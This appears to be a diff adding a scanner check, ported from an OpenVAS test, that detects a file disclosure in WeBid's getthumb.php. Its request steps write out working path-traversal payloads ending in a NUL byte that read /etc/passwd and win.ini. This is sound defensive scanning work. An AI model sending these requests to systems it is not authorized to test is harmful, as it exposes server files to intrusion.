@@ -1,0 +1,135 @@
+# WeBid — remote file disclosure in getthumb.php (w parameter)
+#
+# getthumb.php opens the file named by the w parameter to make a thumbnail, without filtering; a ../ path ending in
+# a NUL byte (%00) makes it return any local file the web server can read.
+#
+# Detection (QoD 75, non-intrusive: read-only GET requests). For each of the web root, /webid and /WeBid:
+#   1. Gate: {dir}/index.php answers 200 and mentions "WeBid"; otherwise the directory is skipped.
+#   2. Control: getthumb.php?fromfile=getthumb.php&w=../../../../../../etc/<random>%00 (a file that does not exist)
+#      must not return a passwd line or a win.ini section; an unanswered control skips the directory.
+#   3. GET getthumb.php?fromfile=getthumb.php&w=../../../../../../etc/passwd%00 (and windows/win.ini) sent verbatim
+#      over a raw socket (an HTTP client would normalise the ../): a reply with root:x:0:0 (or [fonts]) is the finding.
+#
+# Ported from OpenVAS/Greenbone NVT 2012/gb_webid_55080.nasl (GPL-2.0-only).
+# Improvement over the NVT: the product gate and the absent-file control, so a server returning a canned file for
+# every name is discarded; the NVT needs a prior detection of the application.
+uid: c3a58e0f-92d1-47b6-a4e8-1f7d06b3952c
+name: "WeBid getthumb.php w parameter file disclosure"
+description: |
+  Detects the file disclosure in the getthumb.php script of WeBid (w parameter).
+
+  For the web root and the /webid and /WeBid directories, the test checks that the index page belongs to WeBid, then
+  requests getthumb.php with a ../ path to a file that does not exist as a control, then with a path to /etc/passwd
+  and windows/win.ini ending in a NUL byte. The finding is reported when only the real file paths return the content
+  of the file (a root entry, or the [fonts] section). The test only reads files.
+cves: []
+severity: medium
+category: file-read
+confidence_base: 0.30
+tags: [webid, lfi, php]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: init-gate
+    action: set_var
+    var_name: gate
+    var_value: {status: 0, body: ""}
+    loop:
+      var: dir
+      over: ["", "/webid", "/WeBid"]
+
+  - id: init-gate2x
+    action: set_var
+    var_name: gate2
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+
+  - id: init-pw
+    action: set_var
+    var_name: pw
+    var_value: {connected: false, banner: ""}
+
+  - id: init-ini
+    action: set_var
+    var_name: ini
+    var_value: {connected: false, banner: ""}
+
+  - id: init-res
+    action: set_var
+    var_name: res
+    var_value: {ok: false, ready: false}
+
+  - id: gate-index
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/index.php"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: gate2
+
+  - id: gate-check
+    action: script
+    store_as: res
+    code: |
+      let ok = |r| { r.status == 200 && type_of(r.body) == "string" && ereg("(WeBid|webid)", r.body) };
+      #{ ok: false, ready: ok.call(gate2) }
+
+  - id: rand
+    action: script
+    store_as: rnd
+    condition: "res.ready"
+    code: |
+      "noctis" + rand_hex(8)
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    condition: "res.ready"
+    send: "GET {{dir}}/getthumb.php?fromfile=getthumb.php&w=../../../../../../etc/{{rnd}}%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    store_as: ctl
+
+  - id: read-passwd
+    action: tcp_connect
+    port: "{{port}}"
+    condition: "res.ready && ctl.connected && type_of(ctl.banner) == \"string\" && ctl.banner != \"\""
+    send: "GET {{dir}}/getthumb.php?fromfile=getthumb.php&w=../../../../../../etc/passwd%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    store_as: pw
+
+  - id: read-ini
+    action: tcp_connect
+    port: "{{port}}"
+    condition: "res.ready && ctl.connected && type_of(ctl.banner) == \"string\" && ctl.banner != \"\""
+    send: "GET {{dir}}/getthumb.php?fromfile=getthumb.php&w=../../../../../../windows/win.ini%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    store_as: ini
+
+  - id: check
+    action: script
+    store_as: res
+    condition: "res.ready && ctl.connected && type_of(ctl.banner) == \"string\" && ctl.banner != \"\""
+    code: |
+      let body = |r| { if type_of(r.banner) == "string" { r.banner } else { "" } };
+      let hit = |r| { ereg("root:.*:0:0", body.call(r)) || stridx(body.call(r), "[fonts]") >= 0 };
+      #{ ok: (hit.call(pw) || hit.call(ini)) && !hit.call(ctl), ready: true }
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "WeBid getthumb.php w parameter file disclosure"
+        description: "{{dir}}/getthumb.php returned the content of a local file for a ../ path in its w parameter (root entry of /etc/passwd or the [fonts] section of win.ini), and nothing for a file that does not exist: any file readable by the web server can be disclosed."
+        remediation: "Update WeBid; the w parameter of getthumb.php must never be used as a file name."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{dir}}/getthumb.php?fromfile=getthumb.php&w=../../../../../../etc/passwd%00 on port {{port}} returned the content of a local file; a nonexistent file did not"
+      stop: true
